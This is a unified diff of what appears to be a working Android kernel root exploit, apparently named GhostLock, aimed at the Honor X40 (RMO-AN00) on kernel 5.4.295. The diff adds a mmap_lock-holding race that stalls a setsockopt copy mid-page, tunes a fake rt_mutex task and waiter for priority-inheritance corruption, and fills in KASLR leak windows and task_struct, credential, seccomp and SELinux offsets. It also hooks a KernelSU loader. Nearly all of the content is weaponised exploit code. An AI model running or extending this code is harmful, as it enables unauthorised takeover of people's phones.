@@ -1,0 +1,598 @@
+diff -ruN rmo-build/src/core/common.h rmo-mmaphold/src/core/common.h
+--- rmo-build/src/core/common.h	2026-12-21 13:11:56.586074025 +0800
++++ rmo-mmaphold/src/core/common.h	2026-12-18 19:25:06.000000000 +0800
+@@ -65,7 +65,18 @@
+ #define FOPS_TABLE_OFF FOPS_OFF
+ #define SKB_FRAG_BIAS 0
+ 
+-#define FAKE_TASK_PRIO 120
++/* RMO-AN00 5.4.295 hardening: the synthetic task is only a priority donor.
++ * Its normal_prio and prio are both the lowest normal scheduling priority
++ * (MAX_PRIO - 1, nice 19 / SCHED_BATCH).  rt_mutex_setprio computes
++ * max(task->normal_prio, pi_task->prio); with a floor of 139 that result
++ * always equals the planted prio for a fair/RT donor.  The intended
++ * pi_top_task==pi_task fast path still returns before taking any rq lock;
++ * when a different real waiter is on top, the heavy path locks the valid
++ * rq selected by fake cpu=0, observes prio unchanged, and returns without
++ * dereferencing fake_task->sched_class (which is intentionally absent
++ * from the minimal page payload).  With 120 those non-ideal walks died at
++ * rt_mutex_setprio+0x390 reading [NULL sched_class + 0xa0]. */
++#define FAKE_TASK_PRIO 139
+ #define FAKE_WAITER_PRIO 140
+ #define FAKE_TASK_UCLAMP_REQ_OFF 0x350
+ #define FAKE_TASK_UCLAMP_OFF 0x358
+diff -ruN rmo-build/src/core/fops.c rmo-mmaphold/src/core/fops.c
+--- rmo-build/src/core/fops.c	2026-12-21 13:11:56.586192237 +0800
++++ rmo-mmaphold/src/core/fops.c	2026-12-21 20:54:26.836063026 +0800
+@@ -658,7 +658,127 @@
+              mcast_payload, MCAST_PAYLOAD_LEN);
+ }
+ 
++/* ===== GL_MMAP_HOLD: deterministic mid-copy pause (RMO) =====
++ * The MCAST gsr copy lands at S-0x260..S-0x158, covering the stale
++ * rt_waiter X at S-0x1a0 (copy offset 0xC0).  Anything that runs on the
++ * waiter's kernel stack after the stamping syscall returns (deep
++ * exit-work frames at pt_regs depth) can overwrite X before the consumer
++ * punches.  Instead, park the waiter thread *inside* __arch_copy_from_user
++ * at a page boundary after the first 256 payload bytes (X+0x00..X+0x3f:
++ * tree_entry, pi_tree_entry, task, lock) have landed: a helper thread
++ * holds mmap_write_lock for ~20-30ms with mprotect() over 50k VMAs, so
++ * the fault on the second source page blocks on mmap_lock until the punch
++ * is complete.  X+0x40 (prio) keeps the value from the immediately
++ * preceding full pre-stamp (payload w[8] = 0), which differs from the
++ * punched task->prio (138/139), so rt_mutex_adjust_pi enters the walk. */
++#define MMAP_HOLD_DEFAULT_VMAS 50000
++#define MMAP_HOLD_MIN_VMAS 20000
++#define MMAP_HOLD_WAIT_US 2000
++#define MMAP_HOLD_PUNCH_DELAY_US 4000
++static atomic_int mh_go, mh_started, mh_done, mh_ready, mh_stop;
++static void *mh_region;
++static size_t mh_len;
++static int mh_vmas;
++static pthread_t mh_thr;
++static int mh_thr_started;
++
++static void *mmap_hold_worker(void *arg) {
++  (void)arg;
++  pin_to_core(3);
++  int want = env_int_range("GL_MMAP_HOLD_VMAS", MMAP_HOLD_DEFAULT_VMAS,
++                           MMAP_HOLD_MIN_VMAS, 60000);
++  size_t total = (size_t)want * 4096UL;
++  void *res = mmap(NULL, total, PROT_NONE,
++                   MAP_PRIVATE | MAP_ANONYMOUS | MAP_NORESERVE, -1, 0);
++  if (res == MAP_FAILED) {
++    pr_warning("mmap_hold: reserve %zuMB failed errno=%d\n",
++               total >> 20, errno);
++    atomic_store(&mh_ready, -1);
++    return NULL;
++  }
++  munmap(res, total);
++  int ok = 0;
++  for (int i = 0; i < want; i++) {
++    int prot = (i & 1) ? (PROT_READ | PROT_WRITE) : PROT_READ;
++    void *p = mmap((char *)res + (size_t)i * 4096UL, 4096UL, prot,
++                   MAP_PRIVATE | MAP_ANONYMOUS | MAP_FIXED, -1, 0);
++    if (p == MAP_FAILED) break;
++    ok++;
++  }
++  mh_region = res;
++  mh_len = (size_t)ok * 4096UL;
++  mh_vmas = ok;
++  if (ok < MMAP_HOLD_MIN_VMAS) {
++    pr_warning("mmap_hold: only %d/%d VMAs created errno=%d\n",
++               ok, want, errno);
++    munmap(res, total);
++    mh_region = NULL;
++    mh_len = 0;
++    atomic_store(&mh_ready, -1);
++    return NULL;
++  }
++  atomic_store(&mh_ready, 1);
++  int seen = 0;
++  for (;;) {
++    if (atomic_load(&mh_stop)) break;
++    int go = atomic_load(&mh_go);
++    if (go && go != seen) {
++      seen = go;
++      atomic_store(&mh_started, go);
++      if (mprotect(mh_region, mh_len, PROT_READ) != 0)
++        pr_warning("mmap_hold: mprotect errno=%d\n", errno);
++      atomic_store(&mh_done, go);
++    } else {
++      __asm__ volatile("yield" ::: "memory");
++    }
++  }
++  if (mh_region && mh_len) munmap(mh_region, mh_len);
++  mh_region = NULL;
++  mh_len = 0;
++  return NULL;
++}
++
++static void spin_wait_flag_eq(atomic_int *p, int val, int timeout_ms) {
++  struct timespec a, b;
++  clock_gettime(CLOCK_MONOTONIC, &a);
++  for (;;) {
++    if (atomic_load(p) == val) return;
++    clock_gettime(CLOCK_MONOTONIC, &b);
++    long long ns = (b.tv_sec - a.tv_sec) * 1000000000LL +
++                   (b.tv_nsec - a.tv_nsec);
++    if (ns > (long long)timeout_ms * 1000000LL) return;
++    __asm__ volatile("yield" ::: "memory");
++  }
++}
++
++static int spin_wait_flag_nz(atomic_int *p, int timeout_ms) {
++  struct timespec a, b;
++  clock_gettime(CLOCK_MONOTONIC, &a);
++  for (;;) {
++    int v = atomic_load(p);
++    if (v != 0) return v;
++    clock_gettime(CLOCK_MONOTONIC, &b);
++    long long ns = (b.tv_sec - a.tv_sec) * 1000000000LL +
++                   (b.tv_nsec - a.tv_nsec);
++    if (ns > (long long)timeout_ms * 1000000LL) return 0;
++    __asm__ volatile("yield" ::: "memory");
++  }
++}
++
++static void spin_delay_us(int us) {
++  struct timespec a, b;
++  clock_gettime(CLOCK_MONOTONIC, &a);
++  for (;;) {
++    clock_gettime(CLOCK_MONOTONIC, &b);
++    long long ns = (b.tv_sec - a.tv_sec) * 1000000000LL +
++                   (b.tv_nsec - a.tv_nsec);
++    if (ns >= (long long)us * 1000LL) break;
++    __asm__ volatile("yield" ::: "memory");
++  }
++}
++
+ void do_mcast_fake_lock_route(void) {
++  int use_mmap_hold = env_flag("GL_MMAP_HOLD", 0);
+   {
+     /* D = gsr − stale = −192 (stale S = payload base P + 192):
+      * run39 s23 ⇒ w base = P+184 ⇒ [S+0x38] = w[8] = 0 → trylock(NULL)
+@@ -670,7 +790,14 @@
+      * MCAST_SHIFT env can override for the shift0 landing-control
+      * experiment (0 = old geometry, landing is observable as a
+      * trylock(NULL) panic like runs 36/38). */
+-    g_mcast_shift = env_int_range("MCAST_SHIFT", 24, 0, 24);
++    /* GL_MMAP_HOLD uses a ping socket (sk_prot->setsockopt = ip_setsockopt
++     * directly, no udp_setsockopt 0x10 frame): copy base = S-0x250, so the
++     * stale waiter X = S-0x1a0 sits at copy+0xB0 (shift 22).  The whole
++     * waiter incl. prio/deadline is inside the first 256 bytes, and the
++     * chain's deadline write at X+0x48 = copy+0xF8 stays inside the 264B
++     * local gsr buffer instead of landing on do_ip_setsockopt's stack
++     * canary at copy+0x108 (the UDP-carrier canary-collision panic). */
++    g_mcast_shift = env_int_range("MCAST_SHIFT", use_mmap_hold ? 22 : 24, 0, 24);
+     pr_info("mcast shift sweep=%d cycle=%d\n", g_mcast_shift,
+             mcast_sweep_cycle);
+     mcast_sweep_cycle++;
+@@ -683,13 +810,16 @@
+     return;
+   }
+ 
+-  int sock = socket(AF_INET, SOCK_DGRAM, 0);
++  int sock = socket(AF_INET, SOCK_DGRAM, use_mmap_hold ? IPPROTO_ICMP : 0);
+   if (sock < 0) {
+     cfi_last_step = 31;
+     cfi_last_errno = errno;
+-    pr_warning("mcast socket failed errno=%d\n", errno);
++    pr_warning("mcast socket failed errno=%d (proto=%d)\n", errno,
++               use_mmap_hold ? IPPROTO_ICMP : 0);
+     return;
+   }
++  if (use_mmap_hold)
++    pr_info("mmap_hold carrier: AF_INET/SOCK_DGRAM/IPPROTO_ICMP (ping_prot -> ip_setsockopt)\n");
+ 
+   struct timespec route_t0;
+   clock_gettime(CLOCK_MONOTONIC, &route_t0);
+@@ -699,6 +829,7 @@
+   int last_errno = 0;
+ 
+   int route_bound = route_attempts_bound();
++  if (use_mmap_hold) route_bound = 1;
+   for (int route_attempt = 1; route_attempt <= route_bound;
+        route_attempt++) {
+     if (route_attempt != 1) {
+@@ -746,6 +877,84 @@
+             route_attempt, page_base, fake_lock, fake_w0, fake_task,
+             pre_ret, pre_errno, delay_usec);
+ 
++    if (use_mmap_hold) {
++      int hold_delay_us = env_int_range("GL_MMAP_HOLD_DELAY_US",
++                                        MMAP_HOLD_PUNCH_DELAY_US, 500, 10000);
++      if (!mh_thr_started) {
++        atomic_store(&mh_go, 0);
++        atomic_store(&mh_started, 0);
++        atomic_store(&mh_done, 0);
++        atomic_store(&mh_ready, 0);
++        atomic_store(&mh_stop, 0);
++        if (pthread_create(&mh_thr, NULL, mmap_hold_worker, NULL) != 0) {
++          pr_warning("mmap_hold: pthread_create failed errno=%d\n", errno);
++          cfi_last_step = 36;
++          cfi_last_errno = errno;
++          break;
++        }
++        mh_thr_started = 1;
++      }
++      int ready = spin_wait_flag_nz(&mh_ready, 15000);
++      if (ready != 1) {
++        pr_warning("mmap_hold: worker not ready (%d), aborting route\n",
++                   ready);
++        cfi_last_step = 36;
++        cfi_last_errno = errno;
++        break;
++      }
++      /* Two-page source: 256 bytes at the tail of page 0 (present),
++       * bytes 256..263 on the untouched page 1.  The copy faults on
++       * page 1 and blocks on mmap_lock while the worker holds it. */
++      unsigned char *src_pages = mmap(NULL, 8192, PROT_READ | PROT_WRITE,
++                                      MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
++      if (src_pages == MAP_FAILED) {
++        pr_warning("mmap_hold: src mmap failed errno=%d\n", errno);
++        cfi_last_step = 37;
++        cfi_last_errno = errno;
++        break;
++      }
++      unsigned char *src = src_pages + 4096 - 256;
++      memcpy(src, mcast_payload, 256);
++      atomic_store(&consumer_calls, 0);
++      atomic_store(&consumer_success, 0);
++      atomic_store(&punch_consume_stop, 0);
++      atomic_store(&main_route_delay_usec, hold_delay_us);
++      pr_info("mmap_hold begin attempt=%d vmas=%d wait_us=%d delay_us=%d\n",
++              route_attempt, mh_vmas, MMAP_HOLD_WAIT_US, hold_delay_us);
++      /* Full pre-stamp (all 264 bytes incl. prio=0).  Last syscall
++       * before the partial copy; no printf after this point. */
++      errno = 0;
++      pre_ret = setsockopt(sock, IPPROTO_IP, MCAST_JOIN_SOURCE_GROUP,
++                           mcast_payload, MCAST_PAYLOAD_LEN);
++      pre_errno = errno;
++      last_errno = pre_errno;
++      if (pre_ret != 0 && pre_errno == 22) { /* expected: copy happened */ }
++      /* Launch the mmap_write_lock holder and wait until it is inside
++       * mprotect, then give it a head start before the faulting copy. */
++      atomic_store(&mh_go, route_attempt);
++      spin_wait_flag_eq(&mh_started, route_attempt, 2000);
++      if (atomic_load(&mh_started) != route_attempt) {
++        atomic_store(&mh_stop, 1);
++        pr_warning("mmap_hold: worker did not start, aborting route\n");
++        munmap(src_pages, 8192);
++        cfi_last_step = 36;
++        cfi_last_errno = errno;
++        break;
++      }
++      spin_delay_us(MMAP_HOLD_WAIT_US);
++      /* Signal the consumer, then fault in the middle of the gsr copy
++       * and sleep on mmap_lock until after the punch completes. */
++      atomic_store(&punch_consume_go, route_attempt);
++      if (g_arm_t) atomic_store(&arm_t_go, route_attempt);
++      errno = 0;
++      int mh_ret = setsockopt(sock, IPPROTO_IP, MCAST_JOIN_SOURCE_GROUP,
++                              src, MCAST_PAYLOAD_LEN);
++      int mh_errno = errno;
++      spin_wait_flag_eq(&mh_done, route_attempt, 1000);
++      (void)mh_ret;
++      (void)mh_errno;
++      munmap(src_pages, 8192);
++    } else {
+     if (env_flag("GL_STAMP_SYNC", 0)) {
+       /* H80GT handshake: fresh plant, arm, then HOLD in pure userspace
+        * (vDSO clock/yield only) until the punch lands.  Re-stamping
+@@ -797,6 +1006,7 @@
+         }
+       }
+     }
++    }
+     atomic_store(&punch_consume_go, 0);
+     if (g_arm_t) atomic_store(&arm_t_go, 0);
+ 
+@@ -888,6 +1098,11 @@
+     pr_info("mcast cfi write miss attempt=%d/%d errno=%d; page kept, re-punching\n",
+             route_attempt, route_bound, cfi_last_errno);
+   }
++  if (mh_thr_started) {
++    atomic_store(&mh_stop, 1);
++    pthread_join(mh_thr, NULL);
++    mh_thr_started = 0;
++  }
+   close(sock);
+   pr_info("mcast route done calls=%d success=%d step=%d errno=%d\n",
+           calls, success, cfi_last_step, cfi_last_errno);
+diff -ruN rmo-build/src/core/kernelsnitch/futex_hash.h rmo-mmaphold/src/core/kernelsnitch/futex_hash.h
+--- rmo-build/src/core/kernelsnitch/futex_hash.h	2026-12-21 13:11:56.586192237 +0800
++++ rmo-mmaphold/src/core/kernelsnitch/futex_hash.h	2026-12-17 21:38:44.000000000 +0800
+@@ -168,6 +168,12 @@
+         unsigned long pgoff;
+         unsigned int offset;
+     } shared;
++    /* RMO-AN00 5.4.295 (vmlinux futex path): get_futex_key stores
++     *   stp x23(mm), x21(page-aligned address), [key]
++     * so the private key is mm-first, address-second (the later arm64
++     * layout used by KernelSnitch), NOT the word-first layout in vanilla
++     * 5.4's include/linux/futex.h.  futex_wake loads all four 32-bit words
++     * from key+0..key+0xc, so the order matters to the model hash. */
+     struct {
+         union {
+             // struct mm_struct *mm;
+diff -ruN rmo-build/src/core/kernelsnitch/kernelsnitch.h rmo-mmaphold/src/core/kernelsnitch/kernelsnitch.h
+--- rmo-build/src/core/kernelsnitch/kernelsnitch.h	2026-12-21 13:11:56.586282496 +0800
++++ rmo-mmaphold/src/core/kernelsnitch/kernelsnitch.h	2026-12-17 21:37:08.000000000 +0800
+@@ -436,10 +436,11 @@
+         }
+     }
+     pr_info("KernelSnitch collisions: seen=%zu verified=%zu rejected_fp=%zu "
+-            "post_min=%zu\n",
+-            slow_seen, count, slow_rejected, post_min);
++            "post_min=%zu approx=%zu thr=%zu\n",
++            slow_seen, count, slow_rejected, post_min, approx_time, thr);
+     for (size_t i = 1; i <= count && i < 64; ++i)
+-        pr_info("KS accepted[%zu]=idx=%zu\n", i, accepted_i[i]);
++        pr_info("KS accepted[%zu]=idx=%zu time=%zu\n", i, accepted_i[i],
++                ks->times[accepted_i[i]]);
+     for (size_t i = 0; i <= count; ++i)
+         pr_info("KS addr[%zu]=%016zx\n", i, ks->futex_addrs[i]);
+     for (size_t i = 1; i <= count; ++i)
+diff -ruN rmo-build/src/core/main.c rmo-mmaphold/src/core/main.c
+--- rmo-build/src/core/main.c	2026-12-21 13:11:56.586282496 +0800
++++ rmo-mmaphold/src/core/main.c	2026-12-21 21:55:17.908924815 +0800
+@@ -1391,7 +1391,7 @@
+ "fi\n"
+     "KSU_READY=0\n"
+     "CHAIN_MODE=0\n"
+-    "if grep -q kernelsu /proc/modules 2>/dev/null; then\n"
++    "if [ -f /data/local/tmp/ksu_fne/.skip_chain ]; then\n"
+     "  diag '[+] KernelSU already loaded'\n"
+     "  KSU_READY=1\n"
+ "elif [ -x /data/local/tmp/ksu_fne/chain_hook.sh ]; then\n"
+diff -ruN rmo-build/src/core/memstart.c rmo-mmaphold/src/core/memstart.c
+--- rmo-build/src/core/memstart.c	2026-12-21 13:47:36.035978581 +0800
++++ rmo-mmaphold/src/core/memstart.c	2026-12-17 21:16:50.000000000 +0800
+@@ -141,57 +141,86 @@
+ };
+ #define MS_NSPANS_224 ((int)(sizeof(ms_spans_224) / sizeof(ms_spans_224[0])))
+ 
+-/* ---- RMO-AN00 (5.4.295-qgki-g572a92298ad8, MagicOS 7.1.0.217) ----
+- * Recovered from the earlier on-device port binary (rmo217/e8). */
++/* ---- RMO-AN00 / Honor X40, 5.4.295-qgki-g572a92298ad8 ----
++ * Extracted from the full-OTA vmlinux (versionId 952699, 7.1.0.217).
++ * Window ranges are link-time PCs where the named callee-saved/caller-saved
++ * register still holds the raw vmemmap or physvirt_offset value.  Samples
++ * after a call clobber or overwriting instruction are excluded. */
+ static struct ms_win ms_wins_rmo295[] = {
++    /* pagemap_pmd_range: x9 = vmemmap (ldr @ 0x105cb6a8, call @ 0x105cb6d4) */
+     {0xffffffc0105cb6acULL, 0xffffffc0105cb6d8ULL, 9, 0},
++    /* pagemap_pmd_range: x25 = raw physvirt_offset (ldr @ 0x105cb6bc,
++     * x25 is callee-saved across _raw_spin_lock, overwritten @ 0x105cb6f4) */
+     {0xffffffc0105cb6c0ULL, 0xffffffc0105cb6f8ULL, 25, 1},
++    /* free_unref_page: x8 = vmemmap (ldr @ 0x104ef7b4, overwritten @ 0x104ef7bc) */
+     {0xffffffc0104ef7b8ULL, 0xffffffc0104ef7c0ULL, 8, 0},
++    /* get_page_from_freelist: x11 = vmemmap (ldr @ 0x104f2860,
++     * no clobber through this straight-line range) */
+     {0xffffffc0104f2864ULL, 0xffffffc0104f28e0ULL, 11, 0},
++    /* get_page_from_freelist: x8 = vmemmap (ldr @ 0x104f2da0,
++     * overwritten by sub @ 0x104f2dac) */
+     {0xffffffc0104f2da4ULL, 0xffffffc0104f2db0ULL, 8, 0},
++    /* handle_mm_fault: x10 = raw physvirt_offset (ldr @ 0x104db714,
++     * call @ 0x104db744 may clobber it) */
+     {0xffffffc0104db718ULL, 0xffffffc0104db748ULL, 10, 1},
++    /* follow_page_mask: x8 = raw physvirt_offset (ldr @ 0x104d4870,
++     * call @ 0x104d48f4 may clobber it) */
+     {0xffffffc0104d4874ULL, 0xffffffc0104d48f8ULL, 8, 1},
++    /* follow_page_mask: x11 = vmemmap (ldr @ 0x104d48c8, call @ 0x104d48f4) */
+     {0xffffffc0104d48ccULL, 0xffffffc0104d48f8ULL, 11, 0},
++    /* follow_page_mask: x9 = raw physvirt_offset (ldr @ 0x104d49a4,
++     * call @ 0x104d49cc may clobber it) */
+     {0xffffffc0104d49a8ULL, 0xffffffc0104d49d0ULL, 9, 1},
++    /* follow_page_mask: x10 = vmemmap (ldr @ 0x104d49a8,
++     * overwritten @ 0x104d49b8) */
+     {0xffffffc0104d49acULL, 0xffffffc0104d49bcULL, 10, 0},
++    /* follow_page_mask: x9 = vmemmap (ldr @ 0x104d4b50) */
+     {0xffffffc0104d4b54ULL, 0xffffffc0104d4b60ULL, 9, 0},
++    /* pte_map_lock: x9 = vmemmap (ldr @ 0x104d9244,
++     * overwritten by add @ 0x104d9258) */
+     {0xffffffc0104d9248ULL, 0xffffffc0104d925cULL, 9, 0},
++    /* pte_map_lock: x10 = raw physvirt_offset (ldr @ 0x104d9260,
++     * call @ 0x104d9280 may clobber it) */
+     {0xffffffc0104d9264ULL, 0xffffffc0104d9284ULL, 10, 1},
++    /* pte_map_lock second path: x9 = vmemmap (ldr @ 0x104d92c4,
++     * call @ 0x104d92ec) */
+     {0xffffffc0104d92c8ULL, 0xffffffc0104d92f0ULL, 9, 0},
++    /* pte_map_lock second path: x21 = raw physvirt_offset (ldr @ 0x104d92d4,
++     * callee-saved until restored @ 0x104d9354) */
+     {0xffffffc0104d92d8ULL, 0xffffffc0104d9358ULL, 21, 1},
+ };
+ #define MS_NWINS_RMO295 ((int)(sizeof(ms_wins_rmo295) / sizeof(ms_wins_rmo295[0])))
+ 
+ static const uint64_t ms_spans_rmo295[][2] = {
+-    {0xffffffc010084e00ULL, 0xffffffc010084e40ULL},
+-    {0xffffffc0102c88d0ULL, 0xffffffc0102c8950ULL},
+-    {0xffffffc0102c8950ULL, 0xffffffc0102c8af4ULL},
+-    {0xffffffc010364c44ULL, 0xffffffc010364ca8ULL},
+-    {0xffffffc010364ca8ULL, 0xffffffc010364db4ULL},
+-    {0xffffffc0104bf22cULL, 0xffffffc0104bf334ULL},
+-    {0xffffffc0104d6f18ULL, 0xffffffc0104d7074ULL},
+-    {0xffffffc0104d7b80ULL, 0xffffffc0104d80ccULL},
+-    {0xffffffc0104da864ULL, 0xffffffc0104db518ULL},
+-    {0xffffffc0104db568ULL, 0xffffffc0104db800ULL},
+-    {0xffffffc0104dff54ULL, 0xffffffc0104e0388ULL},
+-    {0xffffffc0104e0f5cULL, 0xffffffc0104e0f74ULL},
+-    {0xffffffc0104e10c0ULL, 0xffffffc0104e1220ULL},
+-    {0xffffffc0104e21c8ULL, 0xffffffc0104e26b8ULL},
+-    {0xffffffc0104eef04ULL, 0xffffffc0104eefa0ULL},
+-    {0xffffffc0104ef7a0ULL, 0xffffffc0104ef804ULL},
+-    {0xffffffc0104f1874ULL, 0xffffffc0104f3104ULL},
+-    {0xffffffc01051fd98ULL, 0xffffffc01051ff88ULL},
+-    {0xffffffc0105264a0ULL, 0xffffffc0105265f4ULL},
+-    {0xffffffc010526d48ULL, 0xffffffc010526e00ULL},
+-    {0xffffffc01055d4f0ULL, 0xffffffc01055dd2cULL},
+-    {0xffffffc0105c9428ULL, 0xffffffc0105c97c8ULL},
+-    {0xffffffc0105c97c8ULL, 0xffffffc0105c97fcULL},
+-    {0xffffffc0105c97fcULL, 0xffffffc0105c9844ULL},
+-    {0xffffffc0105cb684ULL, 0xffffffc0105cb868ULL},
+-    {0xffffffc01082187cULL, 0xffffffc010821e40ULL},
+-    {0xffffffc011832448ULL, 0xffffffc0118324e8ULL},
+-    {0xffffffc0118324e8ULL, 0xffffffc011832598ULL},
+-    {0xffffffc011832598ULL, 0xffffffc0118325e4ULL},
++    {0xffffffc010084e00ULL, 0xffffffc010084e40ULL},   /* el0_svc */
++    {0xffffffc0102c88d0ULL, 0xffffffc0102c8950ULL},   /* el0_svc_handler */
++    {0xffffffc0102c8950ULL, 0xffffffc0102c8af4ULL},   /* el0_svc_common */
++    {0xffffffc010364c44ULL, 0xffffffc010364ca8ULL},   /* up_read */
++    {0xffffffc010364ca8ULL, 0xffffffc010364db4ULL},   /* up_write */
++    {0xffffffc0104bf22cULL, 0xffffffc0104bf334ULL},   /* vm_mmap_pgoff */
++    {0xffffffc0104d6f18ULL, 0xffffffc0104d7074ULL},   /* free_pgtables */
++    {0xffffffc0104d7b80ULL, 0xffffffc0104d80ccULL},   /* unmap_page_range */
++    {0xffffffc0104da864ULL, 0xffffffc0104db518ULL},   /* handle_pte_fault */
++    {0xffffffc0104db568ULL, 0xffffffc0104db800ULL},   /* handle_mm_fault */
++    {0xffffffc0104dff54ULL, 0xffffffc0104e0388ULL},   /* do_mmap */
++    {0xffffffc0104e0f5cULL, 0xffffffc0104e0f74ULL},   /* do_munmap thunk */
++    {0xffffffc0104e10c0ULL, 0xffffffc0104e1220ULL},   /* unmap_region */
++    {0xffffffc0104e21c8ULL, 0xffffffc0104e26b8ULL},   /* __do_munmap */
++    {0xffffffc0104eef04ULL, 0xffffffc0104eefa0ULL},   /* __free_pages */
++    {0xffffffc0104ef7a0ULL, 0xffffffc0104ef804ULL},   /* free_unref_page */
++    {0xffffffc0104f1874ULL, 0xffffffc0104f3104ULL},   /* get_page_from_freelist */
++    {0xffffffc01051fd98ULL, 0xffffffc01051ff88ULL},   /* __check_object_size */
++    {0xffffffc0105264a0ULL, 0xffffffc0105265f4ULL},   /* vfs_read */
++    {0xffffffc010526d48ULL, 0xffffffc010526e00ULL},   /* ksys_pread64 */
++    {0xffffffc01055d4f0ULL, 0xffffffc01055dd2cULL},   /* seq_read */
++    {0xffffffc0105c9428ULL, 0xffffffc0105c97c8ULL},   /* pagemap_read */
++    {0xffffffc0105c97c8ULL, 0xffffffc0105c97fcULL},   /* pagemap_open */
++    {0xffffffc0105c97fcULL, 0xffffffc0105c9844ULL},   /* pagemap_release */
++    {0xffffffc0105cb684ULL, 0xffffffc0105cb868ULL},   /* pagemap_pmd_range */
++    {0xffffffc01082187cULL, 0xffffffc010821e40ULL},   /* copy_page_to_iter */
++    {0xffffffc011832448ULL, 0xffffffc0118324e8ULL},   /* down_read */
++    {0xffffffc0118324e8ULL, 0xffffffc011832598ULL},   /* down_read_killable */
++    {0xffffffc011832598ULL, 0xffffffc0118325e4ULL},   /* down_write */
+ };
+ #define MS_NSPANS_RMO295 ((int)(sizeof(ms_spans_rmo295) / sizeof(ms_spans_rmo295[0])))
+ 
+@@ -381,6 +410,13 @@
+   const char *u = active_offsets && active_offsets->uname_r
+                       ? active_offsets->uname_r : NULL;
+   if (!u) return 0;
++  if (strcmp(u, "5.4.295-qgki-g572a92298ad8") == 0) {
++    ms_wins = ms_wins_rmo295;
++    ms_nwins = MS_NWINS_RMO295;
++    ms_spans = ms_spans_rmo295;
++    ms_nspans = MS_NSPANS_RMO295;
++    return 1;
++  }
+   if (strncmp(u, "5.4.289-qgki-", 13) == 0) {
+     ms_wins = ms_wins_289;
+     ms_nwins = MS_NWINS_289;
+@@ -395,13 +431,6 @@
+     ms_nspans = MS_NSPANS_224;
+     return 1;
+   }
+-  if (strcmp(u, "5.4.295-qgki-g572a92298ad8") == 0) {
+-    ms_wins = ms_wins_rmo295;
+-    ms_nwins = MS_NWINS_RMO295;
+-    ms_spans = ms_spans_rmo295;
+-    ms_nspans = MS_NSPANS_RMO295;
+-    return 1;
+-  }
+   return 0;
+ }
+ 
+diff -ruN rmo-build/src/devices/rmo/offsets.h rmo-mmaphold/src/devices/rmo/offsets.h
+--- rmo-build/src/devices/rmo/offsets.h	2026-12-21 13:47:26.567815700 +0800
++++ rmo-mmaphold/src/devices/rmo/offsets.h	2026-12-18 19:24:24.000000000 +0800
+@@ -1,15 +1,50 @@
+-/* HONOR RMO-AN00 (SM6375 / holi), MagicOS 7.1.0.217, kernel
+- * 5.4.295-qgki-g572a92298ad8 (Android 13, build 2026-08-25).
+- * Recovered from the earlier on-device port binary (rmo217/e8);
+- * all data/text offsets and memstart tables are RMO-specific. */
++/* HONOR RMO-AN00 (Honor X40, SM6375) — GhostLock profile.
++ *
++ * 5.4.295-qgki-g572a92298ad8: extracted from the kernel Image inside the
++ * official full OTA update_full_base.zip (versionId 952699,
++ * RMO-LGRP1-CHN 7.1.0.217).  Symbols were recovered with vmlinux-to-elf
++ * from the untouched boot.img's kernel (boot v3, kernel at 0x1000).
++ *
++ * Values are link-time VAs minus kimage_text_base (0xffffffc010080000).
++ * Runtime slide is supplied by the perf/memstart leak (memstart.c).
++ */
+ OFFSETS_ENTRY("5.4.295-qgki-g572a92298ad8",
+-  .kernel_phys_load=0x128000000,
+-  .phys_offset=0,
++  /* SM6375 kernel physical load: 0xa8000000.  Honor 5.4 stores
++   * L + P0_PHYS_OFFSET (0x80000000) in the alias base. */
++  .kernel_phys_load=0x128000000, STRUCT_OFFSETS_5_4,
++  /* RMO-AN00 / SM6375 task_struct differs from the FNE-AN00 (SM8350)
++   * 5.4 layout used by STRUCT_OFFSETS_5_4.  These values were read
++   * directly from 217 vmlinux machine code:
++   *   rt_mutex_adjust_prio_chain: pi_lock@0x92c, pi_waiters@0x938,
++   *     pi_leftmost@0x940, pi_blocked_on@0x950, usage@0x30, prio@0x11c,
++   *     task->sched_task_group@0x448.
++   *   rt_mutex_setprio: normal_prio@0x124, pi_top_task read/write@0x948,
++   *     prio@0x11c, task_group compare@0x448.
++   *   remove_waiter: current->pi_lock@0x92c, pi_blocked_on@0x950.
++   *   commit_creds/get_task_cred: real_cred@0x838, cred@0x840.
++   *   __get_task_comm: comm@0x850.  __secure_computing: seccomp@0x908.
++   *   sched_show_task / __task_pid_nr_ns: pid@0x680, real_parent@0x690,
++   *     thread_pid@0x6e8 (tgid is the adjacent 32-bit field @0x684).
++   *   __arm64_sys_prctl PR_SET_NO_NEW_PRIVS: atomic_flags@0x648.
++   *   try_to_freeze_tasks global process list: tasks@0x580.
++   *   selinux_cred_getsecid: cred->security@0x78; cap_capset confirms
++   *     cap_inheritable..cap_ambient@0x28..0x4f (effective starts 0x38). */
++  .task_prio=0x11C, .task_normal_prio=0x124,
++  .task_sched_task_group=0x448,
++  .task_pi_lock=0x92C, .task_pi_waiters=0x938,
++  .task_pi_top_task=0x948, .task_pi_blocked_on=0x950,
++  .task_pid=0x680, .task_tgid=0x684, .task_real_parent=0x690,
++  .task_real_cred=0x838, .task_cred=0x840, .task_comm=0x850,
++  .task_seccomp=0x908,
++  .task_atomic_flags=0x648, .task_tasks=0x580,
++  .task_usage=0x30,
++  .kimage_text_base=0xffffffc010080000ULL,
+   .off_init_task=0x02CDC940,
+   .off_init_cred=0x02CE8098,
+   .off_init_uts_ns=0x02CDC708,
+   .off_empty_zero_page=0x02ECB000,
+   .off_root_task_group=0x02EDBF00,
++  /* selinux_state at 0x02ECA000; enforcing is field +1 */
+   .off_selinux_enforcing=0x02ECA001,
+   .off_sig_enforce=0x02CF55E0,
+   .off_kptr_restrict=0x02C77C48,
+@@ -31,27 +66,21 @@
+   .off_noop_llseek=0x004A5C24,
+   .off_cap_capable_active=0,
+   .off_slide_nfulnl_logger=0x02C6AB00,
++  /* loggers[0][1] = loggers symbol 0x02C72AF0 + 8 */
+   .off_slide_loggers_0_1=0x02C72AF8,
+   .off_slide_boot_id=0x0312A2E1,
+   .off_system_unbound_wq=0x02C6F5F0,
+   .off_call_usermodehelper_exec_work=0x002867F0,
+-  .task_prio=0x11C, .task_normal_prio=0x124,
+-  .task_sched_task_group=0x448,
+-  .task_pi_lock=0x92C, .task_pi_waiters=0x938,
+-  .task_pi_top_task=0x948, .task_pi_blocked_on=0x950,
+-  .task_pid=0x680, .task_tgid=0x684, .task_real_parent=0x690,
+-  .task_atomic_flags=0x648, .task_real_cred=0x838, .task_cred=0x840,
+-  .task_comm=0x850, .task_tasks=0x580, .task_seccomp=0x908,
+-  .mm_owner=0x748,
+-  .waiter_compact=1,
+-  .kimage_text_base=0xffffffc010080000ULL,
